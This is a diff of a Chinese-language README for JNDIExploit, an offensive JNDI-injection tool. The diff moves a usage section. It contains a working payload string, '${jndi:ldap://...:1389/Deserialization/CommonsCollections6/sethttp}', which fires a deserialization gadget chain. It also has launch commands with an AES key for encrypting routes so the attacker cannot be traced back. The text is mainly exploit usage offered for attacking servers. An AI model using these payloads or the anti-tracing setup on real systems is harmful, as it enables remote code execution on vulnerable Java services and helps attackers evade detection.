@@ -23,7 +23,16 @@ Usage: java -jar JNDIExploit-[version].jar --jndi [options]
 java -jar JNDIExploit-[version].jar --jndi -i 127.0.0.1
 ```
 
-+ 对路由加密反溯源
++ 对于BCEL这种超长请求，可以从http处取参，来减少请求长度
+
+先发http请求参数，在发jndi payload
+```
+${jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections6/sethttp}
+```
+
+![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230705100008.png)
+
++ 对路由加密反溯源，启动时需要把 AESkey 加上
 ```
 java -jar JNDIExploit-2.6.jar --jndi -i 127.0.0.1 -ak 3yWm2mOpXudIPTqM
 ```
@@ -98,15 +107,6 @@ public class Main {
   }
 }
 ```
-
-+ 对于BCEL这种超长请求，可以从http处取参，来减少请求长度
-
-先发http请求参数，在发jndi payload
-```
-${jndi:ldap://127.0.0.1:1389/Deserialization/CommonsCollections6/sethttp}
-```
-
-![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdown%E5%BE%AE%E4%BF%A1%E6%88%AA%E5%9B%BE_20230705100008.png)
 
 </details>
 
